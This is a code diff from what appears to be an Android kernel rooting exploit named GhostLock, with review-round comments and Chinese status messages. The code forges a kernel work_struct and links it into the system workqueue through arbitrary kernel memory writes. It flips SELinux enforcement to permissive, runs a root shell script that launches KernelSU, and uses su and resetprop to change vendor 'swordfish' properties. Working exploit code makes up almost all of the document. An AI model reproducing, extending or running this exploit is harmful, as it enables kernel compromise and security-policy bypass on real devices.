+          /* round 32 (UMH-F4): end timestamp sanity — must be positive, not
+           * before the RESULT ts, and not in the future (3600 s skew). */
+          if (tt <= 0 || tt < v->ts || tt > (long)time(NULL) + 3600) {
+            v->stale = 1;
+            snprintf(v->why, sizeof(v->why),
+                     "bad script-end timestamp %ld (RESULT ts=%ld now=%ld)",
+                     tt, v->ts, (long)time(NULL));
+            return;
+          }
+          v->end_seen = 1;
+          v->end_ksu = k;
+          v->end_sf = s;
+          v->end_enforce = e;
+          v->end_ts = tt;
+        }
+      }
+    }
+  }
 }
 
+
+/*
+ * AUDIT H-2 (round 29): how long to wait for the script verdict after the
+ * kernel reports execve succeeded. GHOSTLOCK_UMH_WAIT, strict integer 1..180
+ * seconds; absent or invalid -> 90 (the default; round-28 default-path script
+ * took ~53 s from execve to its first RESULT, so 3 s was never enough). The
+ * budget starts when install_umh_root() observes retval==0, not at process
+ * launch.
+ */
+static long umh_verify_wait_seconds(void) {
+  const char *v = getenv("GHOSTLOCK_UMH_WAIT");
+  if (!v || !v[0]) {
+    return 90;
+  }
+  errno = 0;
+  char *end = NULL;
+  long n = strtol(v, &end, 10);
+  if (errno != 0 || end == v || *end != '\0' || n < 1 || n > 180) {
+    pr_warning("umh: invalid GHOSTLOCK_UMH_WAIT=%s (accepted 1..180) — "
+               "using default 90\n", v);
+    fsync(STDERR_FILENO);
+    return 90;
+  }
+  return n;
+}
 static void write_sf_watch_script(void) {
   /*
    * AUDIT H-6 (2026-12-05): same symlink/planting concern as the root
@@ -605,31 +840,28 @@ static void write_sf_watch_script(void) {
   }
   const char *script =
       "#!/system/bin/sh\n"
-      "# GhostLock Swordfish watcher - exec'd detached by the exploit.\n"
-      "# Retries the shell->su setprop path (the only one proven live)\n"
-      "# until BOTH props verify 0 via getprop, then writes the verdict.\n"
-      /* AUDIT H-2 remain (round 3, 2026-12-06): remove our own script on exit.
-       * This one runs as the shell uid, not root, so it is a weaker surface
-       * than the root script — but it is exec'd from a world-writable
-       * directory and is a leftover artifact either way. Best-effort (a
-       * SIGKILL skips the trap); the status file is deliberately KEPT because
-       * it is the operator gate. */
       "trap 'rm -f -- \"$0\"' EXIT\n"
       "SF=/data/local/tmp/ghostlock_swordfish.txt\n"
       "echo \"watcher pid=$$ start=$(date +%s) uid=$(id -u)\" >> \"$SF\"\n"
       "ok=0\n"
       "w=0\n"
-      "while [ \"$w\" -lt 45 ]; do\n"
+      "has_su=0\n"
+      "if [ -x /system/bin/su ]; then has_su=1; fi\n"
+      "# AUDIT R42: do NOT break on script RESULT or arbitrary sf-done; verify the\n"
+      "# actual getprop values every round. Bounded to 40 rounds / 40s wall clock,\n"
+      "# at most one su -c per round, and keep trying setprop while props stay 1.\n"
+      "t0=$(date +%s)\n"
+      "while [ \"$w\" -lt 40 ]; do\n"
+      "  LA=$(getprop persist.sys.swordfish.launchapp.enable)\n"
+      "  IN=$(getprop persist.sys.swordfish.installapp.enable)\n"
+      "  if [ \"$LA\" = \"0\" ] && [ \"$IN\" = \"0\" ]; then ok=1; break; fi\n"
+      "  now=$(date +%s)\n"
+      "  if [ $((now - t0)) -ge 40 ]; then break; fi\n"
       "  w=$((w+1))\n"
-      "  if [ -x /system/bin/su ]; then\n"
-      "    /system/bin/su -c 'setprop persist.sys.swordfish.launchapp.enable "
-      "0; setprop persist.sys.swordfish.installapp.enable 0' >/dev/null 2>&1\n"
-      "    /system/bin/su -c 'resetprop persist.sys.swordfish.launchapp."
-      "enable 0; resetprop persist.sys.swordfish.installapp.enable 0' "
-      ">/dev/null 2>&1\n"
-      "  else\n"
-      "    setprop persist.sys.swordfish.launchapp.enable 0 >/dev/null 2>&1\n"
-      "    setprop persist.sys.swordfish.installapp.enable 0 >/dev/null 2>&1\n"
+      "  setprop persist.sys.swordfish.launchapp.enable 0 >/dev/null 2>&1\n"
+      "  setprop persist.sys.swordfish.installapp.enable 0 >/dev/null 2>&1\n"
+      "  if [ \"$has_su\" = \"1\" ]; then\n"
+      "    /system/bin/su -c 'setprop persist.sys.swordfish.launchapp.enable 0; setprop persist.sys.swordfish.installapp.enable 0; if [ -x /data/adb/ksu/bin/resetprop ]; then /data/adb/ksu/bin/resetprop persist.sys.swordfish.launchapp.enable 0; /data/adb/ksu/bin/resetprop persist.sys.swordfish.installapp.enable 0; fi' >/dev/null 2>&1\n"
       "  fi\n"
       "  LA=$(getprop persist.sys.swordfish.launchapp.enable)\n"
       "  IN=$(getprop persist.sys.swordfish.installapp.enable)\n"
@@ -637,34 +869,66 @@ static void write_sf_watch_script(void) {
       "  if [ \"$w\" = \"1\" ] || [ $((w % 5)) = \"0\" ]; then\n"
       "    echo \"watcher attempt=$w launch=[$LA] install=[$IN]\" >> \"$SF\"\n"
       "  fi\n"
-      "  sleep 3\n"
+      "  sleep 1\n"
       "done\n"
       "LA=$(getprop persist.sys.swordfish.launchapp.enable)\n"
       "IN=$(getprop persist.sys.swordfish.installapp.enable)\n"
       "if [ \"$LA\" = \"0\" ] && [ \"$IN\" = \"0\" ]; then ok=1; fi\n"
       "if [ \"$ok\" = \"1\" ]; then\n"
-      "  echo \"watcher RESULT=OK attempt=$w launch=[$LA] install=[$IN] "
-      "end=$(date +%s)\" >> \"$SF\"\n"
+      "  echo \"watcher RESULT=OK attempt=$w launch=[$LA] install=[$IN] end=$(date +%s)\" >> \"$SF\"\n"
       "else\n"
-      "  echo \"watcher RESULT=FAIL attempts=$w launch=[$LA] install=[$IN] "
-      "end=$(date +%s)\" >> \"$SF\"\n"
+      "  echo \"watcher RESULT=FAIL attempts=$w launch=[$LA] install=[$IN] end=$(date +%s)\" >> \"$SF\"\n"
       "fi\n";
+  /* AUDIT L-7 (round 29): a single write() may be short or EINTR; the old
+   * code only warned and then chmod'ed/left a truncated script that
+   * `sh <path>` would execute. Loop until every byte is written; on any hard
+   * error warn, unlink the partial file and return without exposing it. */
   size_t slen = strlen(script);
-  ssize_t wr = write(sfd, script, slen);
-  if (wr != (ssize_t)slen) {
-    pr_warning("umh: short write of watcher script (%zd/%zu) errno=%d\n", wr,
-               slen, errno);
+  size_t off = 0;
+  int werr = 0;
+  while (off < slen) {
+    ssize_t n = write(sfd, script + off, slen - off);
+    if (n < 0) {
+      if (errno == EINTR) {
+        continue;
+      }
+      werr = errno;
+      break;
+    }
+    if (n == 0) {
+      werr = EIO;
+      break;
+    }
+    off += (size_t)n;
+  }
+  if (off != slen) {
+    pr_warning("umh: watcher script write failed at %zu/%zu errno=%d — "
+               "removing partial file\n", off, slen, werr);
+    fsync(STDERR_FILENO);
+    close(sfd);
+    unlink(SF_WATCH_SCRIPT);
+    return;
   }
   if (fchmod(sfd, 0755) != 0) {
-    pr_warning("umh: chmod watcher script errno=%d\n", errno);
+    pr_warning("umh: chmod watcher script errno=%d — removing script\n",
+               errno);
+    fsync(STDERR_FILENO);
+    close(sfd);
+    unlink(SF_WATCH_SCRIPT);
+    return;
   }
   close(sfd);
 }
 
 void fork_swordfish_watcher(void) {
-  char *nosf = getenv("GHOSTLOCK_NO_SWORDFISH");
-  if (nosf && nosf[0] == '1') {
+  /* AUDIT M-6 / M-1 (round 29): shared predicates, same as write_root_script
+   * and fops.c — NO_SWORDFISH prefix-'1', SWORDFISH exact "1". */
+  if (umh_env_on("GHOSTLOCK_NO_SWORDFISH")) {
     pr_success("【Swordfish看守器】已禁用\n");
+    return;
+  }
+  if (!umh_swordfish_enabled()) {
+    pr_success("【Swordfish看守器】默认跳过（GHOSTLOCK_SWORDFISH=1 开启）\n");
     return;
   }
 
@@ -746,6 +1010,144 @@ void fork_swordfish_watcher(void) {
 
 /* --- Main UMH root function --------------------------------------------- */
 
+/* Round 43: run in payload (u:r:shell:s0) context after UMH script spawned
+ * setsid ksud. Waits for kernelsu + /system/bin/su, settles load_policy,
+ * verifies su via bounded child exec, sets Swordfish props via su (shell
+ * domain is authorized by --allow-shell), restores and verifies SELinux
+ * enforcing (kernel variable + /sys/fs/selinux/enforce), then appends a
+ * consistent RESULT/end pair for the existing umh_sf_poll() freshness loop. */
+static int umh_magica_post_ksud_c(int fd, uint8_t sel_orig, uintptr_t sel_addr,
+                                  long budget_s, int sf_on,
+                                  dev_t bdev, ino_t bino, off_t bsize,
+                                  int bok) {
+  long budget_ms = budget_s * 1000L;
+  if (budget_ms < 20000) budget_ms = 20000;
+  struct timespec ts0, ts1;
+  clock_gettime(CLOCK_MONOTONIC, &ts0);
+  #define UMH_MAGICA_ELAPSED_MS() ((clock_gettime(CLOCK_MONOTONIC, &ts1), \
+      (long)((ts1.tv_sec - ts0.tv_sec) * 1000L + (ts1.tv_nsec - ts0.tv_nsec) / 1000000L)))
+  int mod = 0;
+  long last_log = -10000;
+  while (UMH_MAGICA_ELAPSED_MS() < budget_ms - 12000) {
+    mod = c_ksu_module_loaded();
+    int su_x = (access("/system/bin/su", X_OK) == 0);
+    long el = UMH_MAGICA_ELAPSED_MS();
+    if (el - last_log >= 3000) {
+      pr_info("umh: C post-ksud wait module=%d su_x=%d t=%ldms\n", mod, su_x, el);
+      fsync(STDERR_FILENO);
+      last_log = el;
+    }
+    if (mod && su_x) break;
+    usleep(250000);
+  }
+  if (mod) {
+    pr_info("umh: C post-ksud module present — settling 5s for load_policy\n");
+    fsync(STDERR_FILENO);
+    sleep(5);
+  }
+  while (UMH_MAGICA_ELAPSED_MS() < budget_ms) {
+    char su_bin[] = "/system/bin/su", su_ca[] = "-c", su_true[] = "true";
+    char *av_true[] = {su_bin, su_ca, su_true, NULL};
+    int src = run_c_cmd_timeout(av_true, 3000);
+    if (src == 0) {
+      int sf_val = 0;
+      if (sf_on) {
+        char cmd_sf[] = "setprop persist.sys.swordfish.launchapp.enable 0; setprop persist.sys.swordfish.installapp.enable 0";
+        char *av_sf[] = {su_bin, su_ca, cmd_sf, NULL};
+        for (int k = 0; k < 5; k++) {
+          (void)run_c_cmd_timeout(av_sf, 5000);
+          char la[PROP_VALUE_MAX] = {0}, in[PROP_VALUE_MAX] = {0};
+          __system_property_get("persist.sys.swordfish.launchapp.enable", la);
+          __system_property_get("persist.sys.swordfish.installapp.enable", in);
+          if (strcmp(la, "0") == 0 && strcmp(in, "0") == 0) { sf_val = 1; break; }
+          usleep(500000);
+        }
+      } else {
+        sf_val = 1;
+      }
+      uint8_t selb = 0xff;
+      kernel_read_data(fd, sel_addr, &selb, sizeof(selb));
+      int fs_e = c_read_enforce_fs();
+      if (selb != sel_orig && (sel_orig == 0 || sel_orig == 1)) {
+        uint8_t want = sel_orig;
+        kernel_write_data(fd, sel_addr, &want, sizeof(want));
+        usleep(100000);
+      }
+      fs_e = c_read_enforce_fs();
+      kernel_read_data(fd, sel_addr, &selb, sizeof(selb));
+      if ((fs_e != (int)sel_orig || selb != sel_orig) &&
+          (sel_orig == 0 || sel_orig == 1)) {
+        char ecmd0[] = "echo 0 > /sys/fs/selinux/enforce";
+        char ecmd1[] = "echo 1 > /sys/fs/selinux/enforce";
+        char *av_e[] = {su_bin, su_ca, sel_orig == 1 ? ecmd1 : ecmd0, NULL};
+        (void)run_c_cmd_timeout(av_e, 4000);
+        usleep(150000);
+        fs_e = c_read_enforce_fs();
+        kernel_read_data(fd, sel_addr, &selb, sizeof(selb));
+      }
+      int enforce_ok = (selb == sel_orig && fs_e == (int)sel_orig);
+      pr_info("umh: C post-ksud check su=1 sf=%d sel_kernel=%u enforce_fs=%d want=%u\n",
+              sf_val, selb, fs_e, (unsigned)sel_orig);
+      fsync(STDERR_FILENO);
+      if (enforce_ok && (!sf_on || sf_val == 1)) {
+        if (!bok) {
+          pr_warning("umh: no freshness baseline for writing RESULT\n");
+          return 0;
+        }
+        int sfd = -1;
+        do { sfd = open(SWORDFISH_STATUS, O_WRONLY | O_APPEND | O_CLOEXEC | O_NOFOLLOW); }
+        while (sfd < 0 && errno == EINTR);
+        if (sfd < 0) {
+          pr_warning("umh: open status for C RESULT failed errno=%d\n", errno);
+          return 0;
+        }
+        struct stat st;
+        if (fstat(sfd, &st) != 0 || st.st_dev != bdev || st.st_ino != bino ||
+            st.st_size < bsize) {
+          close(sfd);
+          pr_warning("umh: status identity changed before C RESULT\n");
+          return 0;
+        }
+        long ts = (long)time(NULL);
+        char pair[256];
+        int pn = snprintf(pair, sizeof(pair),
+          "script RESULT ksu=1 sf=%d enforce=%u ts=%ld\nscript end ksu=1 sf=%d enforce=%u ts=%ld\n",
+          sf_val, (unsigned)selb, ts, sf_val, (unsigned)selb, ts);
+        size_t off = 0;
+        while (pn > 0 && off < (size_t)pn) {
+          ssize_t w = write(sfd, pair + off, (size_t)pn - off);
+          if (w < 0 && errno == EINTR) continue;
+          if (w <= 0) break;
+          off += (size_t)w;
+        }
+        fsync(sfd);
+        close(sfd);
+        if (off != (size_t)pn) {
+          pr_warning("umh: short write of C RESULT pair (%zu/%d)\n", off, pn);
+          return 0;
+        }
+        unlink(UMH_SCRIPT_PATH);
+        pr_success("umh: C post-ksud verified ksu=1 sf=%d enforce=%u -> RESULT/end written\n",
+                   sf_val, (unsigned)selb);
+        fsync(STDERR_FILENO);
+        return 1;
+      }
+    } else {
+      long el = UMH_MAGICA_ELAPSED_MS();
+      if (el - last_log >= 3000) {
+        pr_info("umh: C post-ksud su -c true rc=%d t=%ldms\n", src, el);
+        fsync(STDERR_FILENO);
+        last_log = el;
+      }
+    }
+    usleep(1000000);
+  }
+  #undef UMH_MAGICA_ELAPSED_MS
+  pr_warning("umh: C post-ksud orchestration timed out without verified state\n");
+  fsync(STDERR_FILENO);
+  return 0;
+}
+
 int install_umh_root(int configfs_fd) {
   int fd = configfs_fd;
   uintptr_t wq_image = 0;
@@ -764,6 +1166,18 @@ int install_umh_root(int configfs_fd) {
    */
   int linked = 0;
   int selinux_dropped = 0;
+  /* round 32 (UMH-F1), tightened by round 35 (UMH-F1c): link_attempted is set
+   * just before the worklist link writes (a half-link must still reach
+   * fail_unlink). From that point on EVERY failure sets umh_page_dirty=1 and
+   * linked=1 unconditionally: no unlocked observation can prove the page
+   * clean, so fail_unlink's worklist/SELinux/script work is a best-effort
+   * tear-down only. counters_attempted records that SELinux was dropped and
+   * the pwq counter writes were attempted; it can only be 1 after
+   * link_attempted. Round 35 (UMH-C1): after a link attempt the counters are
+   * deliberately NOT rolled back (a worker may still decrement them) — this
+   * flag only selects the "pwq counters NOT rolled back" warning. */
+  int link_attempted = 0;
+  int counters_attempted = 0;
   uintptr_t worklist = 0;
   uintptr_t fake_entry = 0;
   uintptr_t pwq = 0;
@@ -773,6 +1187,25 @@ int install_umh_root(int configfs_fd) {
   uint32_t nr_inflight = 0;
   uintptr_t selinux_addr = 0;
   uint8_t selinux_orig = 1;
+  /* AUDIT H-2 / M-1 (round 29): freshness baseline for the status file.
+   * Captured right after the single O_TRUNC reset below; only bytes written at
+   * or after the baseline offset in the SAME inode can be this run's verdict. */
+  int sf_base_ok = 0;
+  dev_t sf_base_dev = 0;
+  ino_t sf_base_ino = 0;
+  off_t sf_base_size = 0;
+
+  /* AUDIT H-2 (round 29): install_umh_root() is the only writer of
+   * umh_root_verified (common.h). Clear it on entry so no stale 1 from an
+   * earlier attempt can survive; the caller sets umh_root_done for ur 1/2. */
+  umh_root_verified = 0;
+  /* round 32 (UMH-F1), tightened by round 35 (UMH-F1c): a new UMH injection
+   * starts with a clean-page slate. Every failure path AFTER link_attempted
+   * sets this back to 1 (fail_unlink, unconditionally): no unlocked
+   * observation proves the sprayed workqueue page clean. A failure before any
+   * link attempt leaves it 0 (clean). main.c turns 1 into
+   * ROOT_VERDICT=UMH_PAGE_DIRTY and rc 11. */
+  umh_page_dirty = 0;
 
   /*
    * AUDIT P-1 (round 4, 2026-12-12): pr_error() expands to printf + exit(-1)
@@ -780,9 +1213,10 @@ int install_umh_root(int configfs_fd) {
    * install_child_root() <- try_cfi_stage(), i.e. with *ashmem_misc.fops
    * already pointing at the sprayed page. Exiting from here therefore skips
    * BOTH rollback owners:
-   *
-   *   - this function's own fail_unlink (worklist unlink + pwq counters +
-   *     SELinux restore + root-script unlink), and
+   *   - this function's own fail_unlink (pre-link: root-script unlink; after
+   *     link_attempted: best-effort worklist head repair only — counters NOT
+   *     rolled back, SELinux kept permissive, script left in place, page
+   *     DIRTY), and
    *   - try_cfi_stage()'s `fail:` block, the only other place that writes the
    *     real file_operations table back.
    *
@@ -834,6 +1268,13 @@ int install_umh_root(int configfs_fd) {
     fsync(STDERR_FILENO);
     goto fail_unlink;
   }
+  if (selinux_orig != 0 && selinux_orig != 1) {
+    /* AUDIT R42: never inject with an unknown selinux_enforcing value. */
+    pr_warning("umh: unexpected selinux_orig=%u (expected 0/1) — refusing "
+               "injection before link\n", selinux_orig);
+    fsync(STDERR_FILENO);
+    goto fail_unlink;
+  }
   pr_info("umh: selinux_before=%u\n", selinux_orig);
   fsync(STDERR_FILENO);
 
@@ -843,8 +1284,35 @@ int install_umh_root(int configfs_fd) {
    * Every writer (this process's watcher, the UMH root script) appends after
    * this point, so nothing of this run's is lost. See the helper's comment for
    * why resetting later destroyed the script's verdict lines.
+   *
+   * AUDIT H-2 / M-1 (round 29): the reset is now ALSO the freshness baseline
+   * for the verdict. Immediately after the O_TRUNC we capture the file's
+   * device/inode/size; umh_sf_poll() accepts only newline-terminated lines
+   * that are complete and lie at/after that offset in the same inode. If the
+   * reset OR this stat fails, verification is disabled: the bounded wait
+   * below still runs but can only return 2 (unconfirmed), never 1 — absence of
+   * a fresh verdict must not be reported as success. The injection itself
+   * still proceeds: a stale diagnostic must never block the root attempt.
    */
-  (void)ghostlock_sf_status_reset();
+  sf_base_ok = 0;
+  if (ghostlock_sf_status_reset()) {
+    struct stat bst;
+    if (stat(SWORDFISH_STATUS, &bst) == 0) {
+      sf_base_dev = bst.st_dev;
+      sf_base_ino = bst.st_ino;
+      sf_base_size = bst.st_size;
+      sf_base_ok = 1;
+    } else {
+      pr_warning("umh: cannot stat status baseline errno=%d — verdict "
+                 "verification disabled (will report UNCONFIRMED)\n",
+                 errno);
+      fsync(STDERR_FILENO);
+    }
+  } else {
+    pr_warning("umh: status file reset failed — verdict verification disabled "
+               "(will report UNCONFIRMED, never accept a stale RESULT)\n");
+    fsync(STDERR_FILENO);
+  }
 
   /*
    * AUDIT H-0b (round 2): a failed script write must abort the injection. The
@@ -857,7 +1325,7 @@ int install_umh_root(int configfs_fd) {
      * AUDIT P-1 (round 4): this one was already a pr_warning, but it still
      * `return 0`ed instead of taking fail_unlink. Nothing is linked and SELinux
      * is untouched here, so the only rollback action that applies is the script
-     * unlink — going through fail_unlink keeps the teardown in ONE place, which
+     * unlink — going through fail_unlink keeps the tear-down in ONE place, which
      * is the whole point of the round-3/4 discipline.
      */
     pr_warning("【失败 UMH】root 脚本写入失败 — 拒绝注入（否则可能执行他人文件）"
@@ -876,7 +1344,8 @@ int install_umh_root(int configfs_fd) {
       pwq_wq != wq) {
     /*
      * AUDIT P-1 (round 4): nothing was linked and SELinux was not dropped yet,
-     * so fail_unlink's worklist/counter/SELinux work all short-circuit; what it
+     * so fail_unlink's worklist/SELinux work all short-circuit (round 35: the
+     * pwq counters are no longer rolled back on any path); what it
      * DOES do is unlink the root script created above, and — more importantly —
      * it returns 0 so try_cfi_stage() restores the real fops table instead of
      * the process exiting with the fake one installed.
@@ -924,8 +1393,10 @@ int install_umh_root(int configfs_fd) {
     goto fail_unlink;
   }
 
-  /* Validate pwq state. `refcnt`/`nr_active` are hoisted to the top (P-1)
-   * because fail_unlink's counter rollback reads them. */
+  /* Validate pwq state. `refcnt`/`nr_active` are hoisted to the top (P-1) and
+   * still used by the counter increment below. Round 35 (UMH-F1c):
+   * fail_unlink no longer reads them — after a link attempt the pwq counters
+   * are NOT rolled back. */
   uint32_t color = umh_read32(fd, pwq + PWQ_WORK_COLOR_OFF);
   refcnt = umh_read32(fd, pwq + PWQ_REFCNT_OFF);
   nr_active = umh_read32(fd, pwq + PWQ_NR_ACTIVE_OFF);
@@ -979,7 +1450,9 @@ int install_umh_root(int configfs_fd) {
 
   /* Build fake work_struct inside subprocess_info.
    * inflight_addr / nr_inflight / fake_entry are hoisted to the top (AUDIT P-1
-   * round 4) because fail_unlink's counter rollback reads them. */
+   * round 4). Round 35 (UMH-F1c): fail_unlink after a link attempt no longer
+   * writes the pwq counters back, so inflight_addr / nr_inflight are not read
+   * there any more; fake_entry is still compared against the list head. */
   uint64_t umh_work_func = kaslr_base + CALL_UMH_EXEC_WORK_OFF;
   inflight_addr = pwq + PWQ_NR_IN_FLIGHT_OFF + color * sizeof(uint32_t);
   nr_inflight = umh_read32(fd, inflight_addr);
@@ -989,68 +1462,96 @@ int install_umh_root(int configfs_fd) {
   struct umh_subprocess_info fake;
   memset(&fake, 0, sizeof(fake));
   memcpy(fake.work + WORK_DATA_OFF, &work_data, sizeof(work_data));
-  memcpy(fake.work + WORK_ENTRY_OFF, &worklist, sizeof(worklist));
-  memcpy(fake.work + WORK_ENTRY_OFF + sizeof(uint64_t), &worklist,
-         sizeof(worklist));
+  /* AUDIT R42: initialize work->entry self-referencing before linking. */
+  memcpy(fake.work + WORK_ENTRY_OFF, &fake_entry, sizeof(fake_entry));
+  memcpy(fake.work + WORK_ENTRY_OFF + sizeof(uint64_t), &fake_entry,
+         sizeof(fake_entry));
   memcpy(fake.work + WORK_FUNC_OFF, &umh_work_func, sizeof(umh_work_func));
   fake.complete = completion_addr;
   fake.path = sh_path_addr;
   fake.argv = argv_addr;
   fake.envp = envp_addr;
 
-  /* Write structures to kernel page (physmap → pipe) */
+  /* Write structures to kernel page (physmap -> pipe) */
   int data_ok = umh_write_data(fd, umh_data_addr, &umh_data, sizeof(umh_data));
   int work_ok =
       umh_write_data(fd, fake_work_addr, &fake, sizeof(fake));
 
-  /* Link the fake work_struct into pool worklist (step 5).
-   *
-   * AUDIT C-2 (2026-12-05): link LAST and remember it, so every subsequent
-   * failure can unlink. The old code linked here and then returned 0 on
-   * several later paths without ever unlinking, leaving a node on
-   * system_unbound_wq's worklist that pointed at a page we no longer own —
-   * the worker would eventually pick it up and either re-run the root script
-   * at an arbitrary time or parse recycled memory as a subprocess_info.
-   *
-   * (Linking without pool->lock is inherent to this primitive; keeping the
-   * window as short as possible and unlinking on failure is the mitigation.)
-   */
-  int lp_ok = umh_write64(fd, worklist + sizeof(uint64_t), fake_entry);
-  int ln_ok = lp_ok && umh_write64(fd, worklist, fake_entry);
-  linked = ln_ok ? 1 : 0; /* `linked` is hoisted to the top (AUDIT P-1) */
+  /* AUDIT R42: verify the fake objects on the page BEFORE dropping SELinux,
+   * bumping counters, or linking into pool->worklist. A failed readback is a
+   * clean pre-link failure (link_attempted stays 0 -> fail_unlink returns 0). */
+  uint64_t rb_func = 0, rb_complete = 0, rb_path = 0, rb_argv = 0;
+  uint64_t rb_enext = 0, rb_eprev = 0, rb_shpath = 0;
+  umh_read_data(fd, fake_work_addr + WORK_FUNC_OFF, &rb_func, sizeof(rb_func));
+  umh_read_data(fd, fake_work_addr + WORK_ENTRY_OFF, &rb_enext,
+                sizeof(rb_enext));
+  umh_read_data(fd, fake_work_addr + WORK_ENTRY_OFF + sizeof(uint64_t),
+                &rb_eprev, sizeof(rb_eprev));
+  umh_read_data(fd, fake_work_addr + offsetof(struct umh_subprocess_info,
+                                             complete),
+                &rb_complete, sizeof(rb_complete));
+  umh_read_data(fd, fake_work_addr + offsetof(struct umh_subprocess_info, path),
+                &rb_path, sizeof(rb_path));
+  umh_read_data(fd, fake_work_addr + offsetof(struct umh_subprocess_info, argv),
+                &rb_argv, sizeof(rb_argv));
+  umh_read_data(fd, sh_path_addr, &rb_shpath, sizeof(rb_shpath));
+  uint64_t expect_sh8 = 0;
+  memcpy(&expect_sh8, "/system/bin/sh", sizeof(expect_sh8));
+  int ptrs_ok =
+      rb_func == umh_work_func && rb_complete == completion_addr &&
+      rb_path == sh_path_addr && rb_argv == argv_addr &&
+      rb_enext == fake_entry && rb_eprev == fake_entry &&
+      rb_shpath == expect_sh8;
+  if (!data_ok || !work_ok || !ptrs_ok) {
+    pr_warning("【失败 UMH】fake work/umh_data 写入或读回校验失败 data=%d work=%d "
+               "ptrs=%d func=%016llx complete=%016llx -> 干净返回（未链接）\n",
+               data_ok, work_ok, ptrs_ok, (unsigned long long)rb_func,
+               (unsigned long long)rb_complete);
+    fsync(STDERR_FILENO);
+    goto fail_unlink;
+  }
 
-  /*
-   * Restore the worklist to empty. Called on every failure path after a
-   * successful link. Best-effort: if this fails the caller must not reuse
-   * the page.
-   */
-  /* Now (and only now) drop SELinux, immediately before handing control to
-   * the kernel. Everything that could fail cheaply has already passed. */
+  /* AUDIT R42: drop SELinux to permissive AND confirm by readback BEFORE
+   * linking the worklist. On failure do not link; fail_unlink (link_attempted
+   * == 0, linked == 0) restores selinux_orig. */
   uint8_t permissive = 0;
   int sel_ok =
       kernel_write_data(fd, selinux_addr, &permissive, sizeof(permissive)) ==
       (ssize_t)sizeof(permissive);
   selinux_dropped = sel_ok;
-  if (!sel_ok) {
-    /*
-     * AUDIT N-1 (round 3, 2026-12-06): pr_error() is `printf + exit(-1)` and
-     * never returns, so this used to exit BEFORE fail_unlink could unlink the
-     * fake work from pool->worklist. The node points at a page we abandon, and
-     * a worker that picks it up later runs container_of() on recycled memory
-     * (same class as the round-1 dangling fops bug). Warn and fall through so
-     * fail_unlink does its job.
-     */
-    pr_warning("【失败 UMH】selinux 写失败 — 回滚 work 注入\n");
-  } else {
-    pr_info("umh: selinux permissive (was %u)\n", selinux_orig);
+  uint8_t sel_chk = 0xff;
+  if (sel_ok) {
+    kernel_read_data(fd, selinux_addr, &sel_chk, sizeof(sel_chk));
   }
+  if (!sel_ok || sel_chk != permissive) {
+    pr_warning("【失败 UMH】selinux 写/读回确认失败 sel_ok=%d chk=%u -> 不链接\n",
+               sel_ok, sel_chk);
+    fsync(STDERR_FILENO);
+    goto fail_unlink;
+  }
+  pr_info("umh: selinux permissive confirmed (was %u)\n", selinux_orig);
   fsync(STDERR_FILENO);
 
-  /* 6. Increment workqueue counters */
-  int ctr_ok = sel_ok &&
-               umh_write32(fd, inflight_addr, nr_inflight + 1) &&
-               umh_write32(fd, pwq + PWQ_NR_ACTIVE_OFF, nr_active + 1) &&
-               umh_write32(fd, pwq + PWQ_REFCNT_OFF, refcnt + 1);
+  /* AUDIT R42: increment pwq counters BEFORE linking worklist so a worker
+   * cannot dequeue/run the fake work before nr_in_flight is accounted. */
+  counters_attempted = 1;
+  int ctr_ok =
+      umh_write32(fd, inflight_addr, nr_inflight + 1) &&
+      umh_write32(fd, pwq + PWQ_NR_ACTIVE_OFF, nr_active + 1) &&
+      umh_write32(fd, pwq + PWQ_REFCNT_OFF, refcnt + 1);
+  if (!ctr_ok) {
+    pr_warning("【失败 UMH】pwq 计数器递增失败（链接前） -> 干净返回\n");
+    fsync(STDERR_FILENO);
+    goto fail_unlink;
+  }
+
+  /* Link last: entry links point at head, then publish head->prev/next. */
+  int le_ok = umh_write64(fd, fake_entry, worklist) &&
+              umh_write64(fd, fake_entry + sizeof(uint64_t), worklist);
+  link_attempted = 1;
+  int lp_ok = umh_write64(fd, worklist + sizeof(uint64_t), fake_entry);
+  int ln_ok = lp_ok && umh_write64(fd, worklist, fake_entry);
+  linked = lp_ok ? 1 : 0;
 
   pr_info("umh: queued wq=%016zx pwq=%016zx pool=%016zx work=%016zx "
           "entry=%016zx color=%u counters=%u/%u/%u writes=%d/%d/%d/%d/%d\n",
@@ -1059,7 +1560,7 @@ int install_umh_root(int configfs_fd) {
           work_ok, ctr_ok, lp_ok, ln_ok);
   fsync(STDERR_FILENO);
 
-  if (!data_ok || !work_ok || !ctr_ok || !ln_ok) {
+  if (!le_ok || !lp_ok || !ln_ok) {
     goto fail_unlink;
   }
 
@@ -1093,7 +1594,8 @@ int install_umh_root(int configfs_fd) {
      * system_unbound_wq's pool worklist (pointing at a page we abandon),
      * the pwq counters bumped, and SELinux permissive. The `goto fail_unlink`
      * that followed was dead code (confirmed in the emitted assembly).
-     * Warn, then actually take the rollback.
+     * Warn, then actually take the fail_unlink tear-down (dirty-page after
+     * the link attempt).
      */
     pr_warning("【失败 UMH】completion 超时 — 回滚 work 注入\n");
     goto fail_unlink;
@@ -1107,145 +1609,411 @@ int install_umh_root(int configfs_fd) {
   pr_success("ROOT 进程已启动\n");
   fsync(STDERR_FILENO);
   /*
-   * AUDIT A-16 (round 25, 2026-12-12): everything up to here proves only that
-   * the kernel forked `/system/bin/sh <script>` — `complete_done` is set and
-   * `retval == 0` means execve succeeded, nothing more. It does NOT prove the
-   * script ran, that KSU loaded, or that root exists. Printing "ROOT success"
-   * on that basis is the "declare success on a weak signal" failure this
-   * project documents as recurring (the status file's own history records runs
-   * with zero "script RESULT" lines).
+   * AUDIT H-2 (round 29): retval==0 / complete_done only prove that the
+   * kernel's execve("/system/bin/sh") succeeded. Nothing more. The old code
+   * polled <=3 s for "script enter"/"script RESULT" with a needless 1 s early
+   * exit, then always returned 1 and the caller printed ROOT success — even
+   * though round 28's default path took ~53 s to reach RESULT and therefore
+   * never reported one inside that window.
    *
-   * So: give the script a short, bounded window to write its first line, then
-   * report what actually happened. This is best-effort corroboration, not a
-   * gate — the UMH pulse itself already succeeded at this point and reversing
-   * the verdict would be worse than reporting it precisely. The caller sees
-   * the truthfulness in the log; tools/start.sh still re-checks root
-   * independently with `su -c true`.
+   * New contract (common.h): return 1 ONLY when, within a bounded wait, the
+   * status file shows a FRESH "script RESULT ..." line followed by a complete
+   * "script end ..." line and the RESULT enforce= value equals the pre-drop
+   * SELinux value. Freshness = appended at/after the offset captured right
+   * after the single O_TRUNC reset, in the same inode, newline-terminated.
+    * round 34 (UMH-F2b): RESULT and end must additionally agree on ksu= and
